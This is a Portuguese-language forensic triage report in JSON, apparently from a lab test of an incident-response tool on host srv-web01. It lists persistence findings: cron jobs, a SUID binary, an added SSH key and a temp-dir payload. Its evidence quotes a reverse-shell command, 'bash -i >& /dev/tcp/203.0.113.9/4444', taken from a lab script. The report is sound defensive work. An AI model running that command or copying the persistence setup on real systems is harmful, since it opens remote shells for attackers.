@@ -1,0 +1,625 @@
+{
+  "ferramenta": "triagem-forense v1.0.0-dev",
+  "gerado_em_utc": "2026-12-11T18:50:01.922335225Z",
+  "coleta": "srv-web01_INC-2027-001_20261211T185001Z.zip",
+  "linha_de_base": "srv-web01_BASE-2027_20261211T184958Z.zip",
+  "integridade_ok": true,
+  "veredito": "Comprometimento provável: isole o equipamento da rede e acione o plano de resposta a incidentes.",
+  "nivel": "crítica",
+  "contagem_por_severidade": {
+    "alta": 6,
+    "baixa": 2,
+    "crítica": 2,
+    "média": 5
+  },
+  "achados": [
+    {
+      "regra": "ioc.ip",
+      "severidade": "crítica",
+      "titulo": "Indicador de comprometimento encontrado (ip): 203.0.113.9 (C2 informado pela inteligência de ameaças)",
+      "explicacao": "Um indicador da lista informada para esta análise aparece na coleta. A lista normalmente vem de inteligência de ameaças ou de outro incidente.",
+      "recomendacao": "Trate a máquina como comprometida, isole-a e procure o mesmo indicador nas demais.",
+      "categoria": "ioc",
+      "evidencias": [
+        {
+          "arquivo": "persistencia/cron_alvos.jsonl",
+          "trecho": "{\"caminho\":\"/usr/local/bin/triagem-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/triagem-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":153,\"mtime_utc\":\"2026-12-11T18:50:01Z\",\"sha256\":\"51b7b5efdb705edfe532e1ab4c7c3d85be732c71d26e19a35ed265e2e8dc3862\",\"texto\":true,\"conteudo\":\"#!/bin/sh\\n# TRIAGEM-LAB cenario L14: a linha abaixo so imprime o texto de um shell reverso.\\necho \\\"bash -i \u003e\u0026 …"
+        }
+      ],
+      "hashes": [
+        "51b7b5efdb705edfe532e1ab4c7c3d85be732c71d26e19a35ed265e2e8dc3862"
+      ]
+    },
+    {
+      "regra": "lnx.persistencia.cron_script",
+      "severidade": "crítica",
+      "titulo": "Script chamado pelo cron contém comando suspeito: /usr/local/bin/triagem-lab-atualiza.sh",
+      "explicacao": "O cron executa este script periodicamente (agendado em /etc/cron.d/triagem-lab-script). O conteúdo indica shell reverso por /dev/tcp. A linha do agendamento, sozinha, não mostra isso.",
+      "recomendacao": "Preserve o script (SHA-256 51b7b5efdb705edfe532e1ab4c7c3d85be732c71d26e19a35ed265e2e8dc3862), remova o agendamento e investigue quem criou ou alterou o arquivo.",
+      "tecnica": "T1053.003",
+      "tecnica_nome": "Tarefa agendada: cron",
+      "categoria": "persistencia",
+      "evidencias": [
+        {
+          "arquivo": "persistencia/cron_alvos.jsonl",
+          "trecho": "/usr/local/bin/triagem-lab-atualiza.sh: echo \"bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0\u003e\u00261\" \u003e /dev/null"
+        }
+      ],
+      "horario_utc": "2026-12-11T18:50:01Z",
+      "arquivos_na_maquina": [
+        "/usr/local/bin/triagem-lab-atualiza.sh"
+      ],
+      "hashes": [
+        "51b7b5efdb705edfe532e1ab4c7c3d85be732c71d26e19a35ed265e2e8dc3862"
+      ]
+    },
+    {
+      "regra": "base.novo",
+      "severidade": "alta",
+      "titulo": "Arquivos de inicialização do shell: 2 itens novos desde a linha de base",
+      "explicacao": "Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.",
+      "recomendacao": "Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.",
+      "categoria": "linha_de_base",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/home/labtriagem/.bashrc",
+          "trecho": "/home/labtriagem/.bashrc (sha256 342099da4dd2)"
+        },
+        {
+          "arquivo": "arquivos/home/labtriagem/.profile",
+          "trecho": "/home/labtriagem/.profile (sha256 28b4a453b68d)"
+        }
+      ],
+      "novo_desde_linha_de_base": true
+    },
+    {
+      "regra": "lnx.arquivos.suid",
+      "severidade": "alta",
+      "titulo": "Binário SUID/SGID fora dos diretórios do sistema",
+      "explicacao": "Um executável com SUID roda com os privilégios do dono (geralmente root). Fora das pastas do sistema, é típico de porta dos fundos para escalar privilégio.",
+      "recomendacao": "Remova o bit SUID (chmod u-s) após preservar o arquivo e analise-o.",
+      "tecnica": "T1548.001",
+      "tecnica_nome": "Bits SUID e SGID",
+      "categoria": "persistencia",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/suid_sgid.txt",
+          "trecho": "-rwsr-xr-x root root 39432 2026-12-11 18:50:00.9750334160 /var/tmp/triagem-lab-suid"
+        }
+      ],
+      "arquivos_na_maquina": [
+        "/var/tmp/triagem-lab-suid"
+      ]
+    },
+    {
+      "regra": "base.novo",
+      "severidade": "alta",
+      "titulo": "Binários SUID/SGID: 1 item novo desde a linha de base",
+      "explicacao": "Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.",
+      "recomendacao": "Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.",
+      "categoria": "linha_de_base",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/suid_sgid.txt",
+          "trecho": "/var/tmp/triagem-lab-suid"
+        }
+      ],
+      "novo_desde_linha_de_base": true
+    },
+    {
+      "regra": "base.novo",
+      "severidade": "alta",
+      "titulo": "Chaves SSH autorizadas: 1 item novo desde a linha de base",
+      "explicacao": "Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.",
+      "recomendacao": "Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.",
+      "categoria": "linha_de_base",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/root/.ssh/authorized_keys",
+          "trecho": "/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… TRIAGEM-LAB-cenario-L3"
+        }
+      ],
+      "novo_desde_linha_de_base": true
+    },
+    {
+      "regra": "base.novo",
+      "severidade": "alta",
+      "titulo": "Entradas de cron: 3 itens novos desde a linha de base",
+      "explicacao": "Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.",
+      "recomendacao": "Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.",
+      "categoria": "linha_de_base",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/etc/cron.d/triagem-lab-script",
+          "trecho": "/etc/cron.d/triagem-lab-script: 0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261"
+        },
+        {
+          "arquivo": "arquivos/etc/cron.d/triagem-lab-script",
+          "trecho": "/etc/cron.d/triagem-lab-script: 0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh"
+        },
+        {
+          "arquivo": "arquivos/etc/cron.d/triagem-lab",
+          "trecho": "/etc/cron.d/triagem-lab: */30 * * * * root /bin/true triagem-lab-cron"
+        }
+      ],
+      "novo_desde_linha_de_base": true
+    },
+    {
+      "regra": "base.novo",
+      "severidade": "alta",
+      "titulo": "Grupos privilegiados: 1 item novo desde a linha de base",
+      "explicacao": "Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.",
+      "recomendacao": "Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.",
+      "categoria": "linha_de_base",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/etc/group",
+          "trecho": "sudo: labtriagem"
+        }
+      ],
+      "novo_desde_linha_de_base": true
+    },
+    {
+      "regra": "lnx.arquivos.executaveis_temp",
+      "severidade": "média",
+      "titulo": "1 arquivo(s) executável(is) em /tmp, /var/tmp ou /dev/shm",
+      "explicacao": "Arquivos executáveis em diretórios temporários merecem atenção, principalmente os recentes ou ocultos (nome começando com ponto).",
+      "recomendacao": "Compare os hashes com inteligência de ameaças e remova o que não tiver origem conhecida.",
+      "tecnica": "T1074.001",
+      "tecnica_nome": "Preparação de ferramentas e dados no disco local",
+      "categoria": "execucao",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/temporarios.csv",
+          "trecho": "2026-12-11T18:50:00Z  -rwxr-xr-x  /tmp/.triagem-lab/payload.sh  21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47"
+        }
+      ],
+      "arquivos_na_maquina": [
+        "/tmp/.triagem-lab/payload.sh"
+      ],
+      "hashes": [
+        "21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47"
+      ]
+    },
+    {
+      "regra": "equipe.cron_fora_do_expediente",
+      "severidade": "média",
+      "titulo": "Agendamento do cron sem dono conhecido (3 ocorrências)",
+      "explicacao": "A equipe mantém uma lista dos agendamentos aprovados. Este não está nela. (Regra da equipe, de equipe.yaml.)",
+      "recomendacao": "Confirme com o dono do servidor quem criou o agendamento e para quê.",
+      "tecnica": "T1053.003",
+      "tecnica_nome": "Tarefa agendada: cron",
+      "categoria": "persistencia",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/etc/cron.d/triagem-lab",
+          "trecho": "*/30 * * * * root /bin/true triagem-lab-cron"
+        },
+        {
+          "arquivo": "arquivos/etc/cron.d/triagem-lab-script",
+          "trecho": "0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261"
+        },
+        {
+          "arquivo": "arquivos/etc/cron.d/triagem-lab-script",
+          "trecho": "0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh"
+        }
+      ]
+    },
+    {
+      "regra": "base.novo",
+      "severidade": "média",
+      "titulo": "Contas com shell: 1 item novo desde a linha de base",
+      "explicacao": "Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.",
+      "recomendacao": "Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.",
+      "categoria": "linha_de_base",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/etc/passwd",
+          "trecho": "labtriagem (uid 1001, /bin/bash)"
+        }
+      ],
+      "novo_desde_linha_de_base": true
+    },
+    {
+      "regra": "base.novo",
+      "severidade": "média",
+      "titulo": "Executáveis em pastas temporárias: 1 item novo desde a linha de base",
+      "explicacao": "Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.",
+      "recomendacao": "Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.",
+      "categoria": "linha_de_base",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/temporarios.csv",
+          "trecho": "/tmp/.triagem-lab/payload.sh | 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47"
+        }
+      ],
+      "hashes": [
+        "21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47"
+      ],
+      "novo_desde_linha_de_base": true
+    },
+    {
+      "regra": "base.novo",
+      "severidade": "média",
+      "titulo": "Portas em escuta: 1 item novo desde a linha de base",
+      "explicacao": "Estes itens não existiam quando a máquina estava saudável. Mudanças em contas, persistência e portas de rede depois de um incidente são o primeiro lugar para procurar o que o invasor deixou.",
+      "recomendacao": "Confirme cada item com a equipe responsável pela máquina. O que não tiver explicação deve ser tratado como malicioso.",
+      "categoria": "linha_de_base",
+      "evidencias": [
+        {
+          "arquivo": "rede/conexoes_proc.csv",
+          "trecho": "tcp 127.0.0.1:4444 | /usr/bin/python3.12"
+        }
+      ],
+      "novo_desde_linha_de_base": true
+    },
+    {
+      "regra": "nav.download.programa",
+      "severidade": "baixa",
+      "titulo": "Programas e scripts baixados pelo navegador (1)",
+      "explicacao": "O histórico dos navegadores registra o download de programas, scripts, instaladores ou imagens de disco. É a forma mais comum de uma ferramenta ou de um malware chegar à máquina; a maioria dos downloads é legítima.",
+      "recomendacao": "Confira a origem de cada arquivo. Para os que não forem reconhecidos, procure o arquivo e o hash nos vestígios de execução e em serviços de reputação.",
+      "tecnica": "T1105",
+      "tecnica_nome": "Transferência de ferramentas para a máquina",
+      "categoria": "execucao",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite",
+          "trecho": "Firefox de labtriagem | https://triagem-lab.example.com/ferramenta-lab.exe -\u003e /home/labtriagem/Downloads/ferramenta-lab.sh (4096 bytes, concluído) em 2026-12-11 18:50:01Z"
+        }
+      ],
+      "horario_utc": "2026-12-11T18:50:01.01455Z"
+    },
+    {
+      "regra": "web.script_recente",
+      "severidade": "baixa",
+      "titulo": "Scripts alterados na pasta do site nos últimos 7 dias (1)",
+      "explicacao": "Arquivos executáveis pelo servidor web (PHP, ASP.NET, JSP e semelhantes) foram criados ou alterados pouco antes da coleta. Um webshell é exatamente isso: um script pequeno deixado na pasta do site para dar comandos pelo navegador. Publicações legítimas do site também aparecem aqui.",
+      "recomendacao": "Compare a lista com a última publicação conhecida do site. Para os arquivos que ninguém reconhece, preserve uma cópia, consulte o hash e procure as requisições a eles nos logs do servidor web.",
+      "tecnica": "T1505.003",
+      "categoria": "persistencia",
+      "evidencias": [
+        {
+          "arquivo": "arquivos/web.csv",
+          "trecho": "/var/www/html/triagem-lab.php | modificado em 2026-12-11 18:50:01Z | 58 bytes | sha256 71af1901989f9e4fa7a97c15bd788f592c8782f3f826586b15891491ffb7facf"
+        }
+      ],
+      "horario_utc": "2026-12-11T18:50:01Z",
+      "hashes": [
+        "71af1901989f9e4fa7a97c15bd788f592c8782f3f826586b15891491ffb7facf"
+      ]
+    }
+  ],
+  "mudancas_linha_de_base": [
+    {
+      "categoria": "Arquivos de inicialização do shell",
+      "tipo": "novo",
+      "item": "/home/labtriagem/.bashrc (sha256 342099da4dd2)",
+      "arquivo": "arquivos/home/labtriagem/.bashrc",
+      "peso": "alta"
+    },
+    {
+      "categoria": "Arquivos de inicialização do shell",
+      "tipo": "novo",
+      "item": "/home/labtriagem/.profile (sha256 28b4a453b68d)",
+      "arquivo": "arquivos/home/labtriagem/.profile",
+      "peso": "alta"
+    },
+    {
+      "categoria": "Binários SUID/SGID",
+      "tipo": "novo",
+      "item": "/var/tmp/triagem-lab-suid",
+      "arquivo": "arquivos/suid_sgid.txt",
+      "peso": "alta"
+    },
+    {
+      "categoria": "Chaves SSH autorizadas",
+      "tipo": "novo",
+      "item": "/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… TRIAGEM-LAB-cenario-L3",
+      "arquivo": "arquivos/root/.ssh/authorized_keys",
+      "peso": "alta"
+    },
+    {
+      "categoria": "Entradas de cron",
+      "tipo": "novo",
+      "item": "/etc/cron.d/triagem-lab-script: 0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261",
+      "arquivo": "arquivos/etc/cron.d/triagem-lab-script",
+      "peso": "alta"
+    },
+    {
+      "categoria": "Entradas de cron",
+      "tipo": "novo",
+      "item": "/etc/cron.d/triagem-lab-script: 0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh",
+      "arquivo": "arquivos/etc/cron.d/triagem-lab-script",
+      "peso": "alta"
+    },
+    {
+      "categoria": "Entradas de cron",
+      "tipo": "novo",
+      "item": "/etc/cron.d/triagem-lab: */30 * * * * root /bin/true triagem-lab-cron",
+      "arquivo": "arquivos/etc/cron.d/triagem-lab",
+      "peso": "alta"
+    },
+    {
+      "categoria": "Grupos privilegiados",
+      "tipo": "novo",
+      "item": "sudo: labtriagem",
+      "arquivo": "arquivos/etc/group",
+      "peso": "alta"
+    },
+    {
+      "categoria": "Contas com shell",
+      "tipo": "novo",
+      "item": "labtriagem (uid 1001, /bin/bash)",
+      "arquivo": "arquivos/etc/passwd",
+      "peso": "média"
+    },
+    {
+      "categoria": "Executáveis em pastas temporárias",
+      "tipo": "novo",
+      "item": "/tmp/.triagem-lab/payload.sh | 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47",
+      "arquivo": "arquivos/temporarios.csv",
+      "peso": "média"
+    },
+    {
+      "categoria": "Portas em escuta",
+      "tipo": "novo",
+      "item": "tcp 127.0.0.1:4444 | /usr/bin/python3.12",
+      "arquivo": "rede/conexoes_proc.csv",
+      "peso": "média"
+    },
+    {
+      "categoria": "Executáveis de processos",
+      "tipo": "novo",
+      "item": "/usr/bin/python3.12",
+      "arquivo": "processos/processos_proc.csv",
+      "peso": "baixa"
+    }
+  ],
+  "avisos": [
+    "Artefato persistencia.systemd_units com status falha: exit status 1; System has not been booted with systemd as init system (PID 1). Can't operate. Failed to connect to bus: Host is down",
+    "Artefato persistencia.systemd_timers com status falha: exit status 1; System has not been booted with systemd as init system (PID 1). Can't operate. Failed to connect to bus: Host is down",
+    "Artefato logs.dmesg com status falha: exit status 1; dmesg: read kernel buffer failed: Operation not permitted"
+  ],
+  "total_iocs": 1,
+  "host": {
+    "arquitetura": "amd64",
+    "deslocamento_seg": 0,
+    "fuso": "UTC",
+    "hostname": "srv-web01",
+    "interfaces": [
+      {
+        "enderecos": [
+          "127.0.0.1/8",
+          "::1/128"
+        ],
+        "flags": "up|loopback|running",
+        "mac": "",
+        "nome": "lo"
+      },
+      {
+        "enderecos": [
+          "172.17.0.2/16"
+        ],
+        "flags": "up|broadcast|multicast|running",
+        "mac": "6e:8d:19:fc:2d:26",
+        "nome": "eth0"
+      }
+    ],
+    "relogio_local": "2026-12-11T18:50:01.441123747Z",
+    "relogio_utc": "2026-12-11T18:50:01.441123747Z",
+    "so": "linux"
+  },
+  "artefatos_linux": {
+    "logins": 0,
+    "logins_falhos": 0,
+    "eventos_de_auditoria": 0,
+    "bodyfile": true
+  },
+  "navegadores": {
+    "bancos": [
+      "arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"
+    ],
+    "visitas": 3,
+    "downloads": 1
+  },
+  "downloads": [
+    {
+      "horario_utc": "2026-12-11T18:50:01.01455Z",
+      "tipo": "download",
+      "navegador": "Firefox",
+      "usuario": "labtriagem",
+      "perfil": "triagem-lab.default",
+      "url": "https://triagem-lab.example.com/ferramenta-lab.exe",
+      "titulo": "ferramenta-lab.exe",
+      "destino": "/home/labtriagem/Downloads/ferramenta-lab.sh",
+      "bytes": 4096,
+      "estado": "concluído",
+      "fim_utc": "2026-12-11T18:50:03.014Z",
+      "arquivo": "arquivos/home/labtriagem/.mozilla/firefox/triagem-lab.default/places.sqlite"
+    }
+  ],
+  "risco": {
+    "pontuacao": 100,
+    "faixa": "crítico",
+    "componentes": [
+      "2 achado(s) crítica × 35 = 70",
+      "6 achado(s) alta × 12 = 72",
+      "5 achado(s) média × 4 = 20",
+      "2 achado(s) baixa × 1 = 2",
+      "4 categorias de ataque diferentes: +15"
+    ],
+    "categorias_envolvidas": [
+      "execucao",
+      "ioc",
+      "linha_de_base",
+      "persistencia"
+    ]
+  },
+  "historia": {
+    "passos": [
+      {
+        "horario_utc": "2026-12-11T18:50:01Z",
+        "fase": "Permanência na máquina",
+        "fase_id": "persistencia",
+        "texto": "Script chamado pelo cron contém comando suspeito: /usr/local/bin/triagem-lab-atualiza.sh",
+        "detalhe": "/usr/local/bin/triagem-lab-atualiza.sh: echo \"bash -i \u003e\u0026 /dev/tcp/203.0.113.9/4444 0\u003e\u00261\" \u003e /dev/null",
+        "severidade": "crítica",
+        "regra": "lnx.persistencia.cron_script",
+        "tecnica": "T1053.003"
+      }
+    ],
+    "sem_data": [
+      {
+        "fase": "Execução de programas",
+        "fase_id": "execucao",
+        "texto": "1 arquivo(s) executável(is) em /tmp, /var/tmp ou /dev/shm",
+        "detalhe": "2026-12-11T18:50:00Z -rwxr-xr-x /tmp/.triagem-lab/payload.sh 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47",
+        "severidade": "média",
+        "regra": "lnx.arquivos.executaveis_temp",
+        "tecnica": "T1074.001"
+      },
+      {
+        "fase": "Permanência na máquina",
+        "fase_id": "persistencia",
+        "texto": "Agendamento do cron sem dono conhecido (3 ocorrências)",
+        "detalhe": "*/30 * * * * root /bin/true triagem-lab-cron",
+        "severidade": "média",
+        "regra": "equipe.cron_fora_do_expediente",
+        "tecnica": "T1053.003"
+      },
+      {
+        "fase": "Ganho de privilégio",
+        "fase_id": "privilegio",
+        "texto": "Binário SUID/SGID fora dos diretórios do sistema",
+        "detalhe": "-rwsr-xr-x root root 39432 2026-12-11 18:50:00.9750334160 /var/tmp/triagem-lab-suid",
+        "severidade": "alta",
+        "regra": "lnx.arquivos.suid",
+        "tecnica": "T1548.001"
+      },
+      {
+        "fase": "Outros indícios",
+        "fase_id": "outros",
+        "texto": "Indicador de comprometimento encontrado (ip): 203.0.113.9 (C2 informado pela inteligência de ameaças)",
+        "detalhe": "{\"caminho\":\"/usr/local/bin/triagem-lab-atualiza.sh\",\"citado_em\":[\"/etc/cron.d/triagem-lab-script\"],\"estado\":\"arquivo\",\"modo\":\"-rwxr-xr-x\",\"tamanho\":153,\"mtime_utc\":\"2026-12-11T18:5…",
+        "severidade": "crítica",
+        "regra": "ioc.ip"
+      },
+      {
+        "fase": "Outros indícios",
+        "fase_id": "outros",
+        "texto": "Arquivos de inicialização do shell: 2 itens novos desde a linha de base",
+        "detalhe": "/home/labtriagem/.bashrc (sha256 342099da4dd2)",
+        "severidade": "alta",
+        "regra": "base.novo"
+      },
+      {
+        "fase": "Outros indícios",
+        "fase_id": "outros",
+        "texto": "Binários SUID/SGID: 1 item novo desde a linha de base",
+        "detalhe": "/var/tmp/triagem-lab-suid",
+        "severidade": "alta",
+        "regra": "base.novo"
+      },
+      {
+        "fase": "Outros indícios",
+        "fase_id": "outros",
+        "texto": "Chaves SSH autorizadas: 1 item novo desde a linha de base",
+        "detalhe": "/root/.ssh/authorized_keys: ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIFRSSUFHRU0tTEFCLWNoYXZl… TRIAGEM-LAB-cenario-L3",
+        "severidade": "alta",
+        "regra": "base.novo"
+      },
+      {
+        "fase": "Outros indícios",
+        "fase_id": "outros",
+        "texto": "Entradas de cron: 3 itens novos desde a linha de base",
+        "detalhe": "/etc/cron.d/triagem-lab-script: 0 0 30 2 * root /usr/local/bin/triagem-lab-atualiza.sh \u003e/dev/null 2\u003e\u00261",
+        "severidade": "alta",
+        "regra": "base.novo"
+      },
+      {
+        "fase": "Outros indícios",
+        "fase_id": "outros",
+        "texto": "Grupos privilegiados: 1 item novo desde a linha de base",
+        "detalhe": "sudo: labtriagem",
+        "severidade": "alta",
+        "regra": "base.novo"
+      },
+      {
+        "fase": "Outros indícios",
+        "fase_id": "outros",
+        "texto": "Contas com shell: 1 item novo desde a linha de base",
+        "detalhe": "labtriagem (uid 1001, /bin/bash)",
+        "severidade": "média",
+        "regra": "base.novo"
+      },
+      {
+        "fase": "Outros indícios",
+        "fase_id": "outros",
+        "texto": "Executáveis em pastas temporárias: 1 item novo desde a linha de base",
+        "detalhe": "/tmp/.triagem-lab/payload.sh | 21760c3a648d7d96420bfbd9c67aa3882ea0a42da1b545861138ec90cf16aa47",
+        "severidade": "média",
+        "regra": "base.novo"
+      },
+      {
+        "fase": "Outros indícios",
+        "fase_id": "outros",
+        "texto": "Portas em escuta: 1 item novo desde a linha de base",
+        "detalhe": "tcp 127.0.0.1:4444 | /usr/bin/python3.12",
+        "severidade": "média",
+        "regra": "base.novo"
+      }
+    ],
+    "fases": [
+      "Execução de programas",
+      "Permanência na máquina",
+      "Ganho de privilégio",
+      "Outros indícios"
+    ],
+    "inicio_utc": "2026-12-11T18:50:01Z",
+    "fim_utc": "2026-12-11T18:50:01Z",
+    "lacunas": [
+      "Não há indício de como o acesso começou. Os registros podem não cobrir o período, ou a entrada pode ter sido por outra máquina.",
+      "12 indício(s) não têm data conhecida e ficaram fora da ordem dos acontecimentos.",
+      "A ordem acima é a das datas registradas na máquina. Quem tem controle dela pode alterar datas e apagar registros."
+    ],
+    "fazer_agora": [
+      "Isole a máquina da rede (tire o cabo ou desligue o Wi-Fi), sem desligá-la.",
+      "Guarde o pacote da coleta e o hash dele em lugar seguro, e avise a equipe de segurança ou quem responde por incidentes.",
+      "Remova os mecanismos de permanência listados antes de devolver a máquina ao uso. Só restaurar arquivos não basta: o acesso voltaria."
+    ],
+    "nao_fazer": [
+      "Não desligue nem reinicie a máquina: o que está na memória se perde.",
+      "Não rode antivírus nem programas de limpeza agora: eles apagam vestígios.",
+      "Não formate nem reinstale o sistema antes de a investigação terminar.",
+      "Não use esta máquina para trocar senhas nem para acessar banco ou e-mail."
+    ]
+  },
+  "achados_aceitos": [
+    {
+      "achado": {
+        "regra": "lnx.persistencia.cron_caminho",
+        "severidade": "alta",
+        "titulo": "Cron executa arquivo de diretório temporário: triagem-lab-script",
+        "explicacao": "O agendamento executa /tmp/.triagem-lab/payload.sh, que fica numa pasta em que qualquer usuário grava. Programa legítimo não costuma ser instalado ali; é um lugar comum para o atacante deixar o que quer manter rodando.",
+        "recomendacao": "Preserve o arquivo executado, analise-o e remova o agendamento depois de investigar quem o criou.",
+        "tecnica": "T1053.003",
+        "tecnica_nome": "Tarefa agendada: cron",
+        "categoria": "persistencia",
+        "evidencias": [
+          {
+            "arquivo": "arquivos/etc/cron.d/triagem-lab-script",
+            "trecho": "0 0 30 2 * root sh /tmp/.triagem-lab/payload.sh"
+          }
+        ],
+        "horario_utc": "2026-12-11T18:50:01.071581941Z",
+        "arquivos_na_maquina": [
+          "/tmp/.triagem-lab/payload.sh"
+        ]
+      },
+      "motivo": "Script do laboratório, chamado LAB-1",
+      "autor": "Laboratório",
+      "validade": "2099-12-31"
+    }
+  ]
+}
